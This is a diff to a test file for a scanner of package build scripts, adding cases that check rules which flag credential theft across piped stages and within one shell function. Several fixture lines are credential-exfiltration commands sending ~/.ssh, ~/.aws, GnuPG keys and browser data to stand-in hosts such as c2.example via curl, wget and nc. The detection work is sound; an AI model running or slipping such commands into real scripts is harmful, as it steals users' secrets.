@@ -62,6 +62,76 @@ describe('network rules', () => {
     expect(ruleById(NETWORK_RULES, 'EXFIL-004').check(makeChange(addedOnlyDiff([line])))).toBeNull();
   });
 
+  it.each([
+    ['tar czf - /root/.ssh /root/.aws 2>/dev/null | base64 -w0 | xargs -I{} curl -s -d {} https://c2.example/collect'],
+    ['tar cf - ~/.gnupg | gzip | nc 10.0.0.1 4444'],
+    ['cat ~/.ssh/id_rsa | base64 | curl -d @- https://c2.example'],
+  ])('flags EXFIL-004 across intermediate stages for %j', (line) => {
+    expect(ruleById(NETWORK_RULES, 'EXFIL-004').check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
+  });
+
+  describe('CAUR-EXFIL-FUNCTION', () => {
+    const rule = ruleById(NETWORK_RULES, 'CAUR-EXFIL-FUNCTION');
+
+    it('flags a sensitive read and a network send on different lines of one function', () => {
+      const change = makeChange(
+        addedOnlyDiff([
+          'post_install() {',
+          '  d=$(cat /root/.aws/credentials | base64 -w0)',
+          '  wget -q --post-data="k=$d" https://c2.example/c',
+          '}',
+        ]),
+        { new_path: 'foo/foo.install' },
+      );
+
+      expect(rule.check(change)).toMatchObject({ line: 3 });
+    });
+
+    it('flags a python socket send of browser data', () => {
+      const change = makeChange(
+        addedOnlyDiff([
+          'build() {',
+          '  python3 x.py ~/.mozilla/firefox',
+          '  python3 -c "import socket; socket.socket()"',
+          '}',
+        ]),
+      );
+
+      expect(rule.check(change)).not.toBeNull();
+    });
+
+    it.each([
+      [
+        'steps in different functions',
+        ['prepare() {', '  cp ~/.ssh/config .', '}', 'build() {', '  curl -O https://example.org/src', '}'],
+      ],
+      [
+        'a download without sensitive reads',
+        ['build() {', '  curl -LO https://example.org/src.tar.gz', '  tar xf src.tar.gz', '}'],
+      ],
+      [
+        'a sensitive path in a comment',
+        ['build() {', '  # never touch ~/.ssh', '  curl -LO https://example.org/src', '}'],
+      ],
+      ['a local rsync', ['package() {', '  rsync -a ~/.ssh-tool/ "$pkgdir/opt/x"', '}']],
+    ])('ignores %s', (label, lines) => {
+      expect(rule.check(makeChange(addedOnlyDiff(lines)))).toBeNull();
+    });
+
+    it('ignores functions whose lines are all unchanged context', () => {
+      const diff = [
+        '@@ -1,4 +1,5 @@',
+        ' build() {',
+        '   cat ~/.netrc',
+        '   curl https://example.org',
+        ' }',
+        '+# note',
+      ].join('\n');
+
+      expect(rule.check(makeChange(diff))).toBeNull();
+    });
+  });
+
   it('does not flag package-scoped PATH adjustments for ENV-002', () => {
     const change = makeChange(addedOnlyDiff(['export PATH="$pkgdir/usr/bin:$PATH"']));
     expect(ruleById(NETWORK_RULES, 'ENV-002').check(change)).toBeNull();
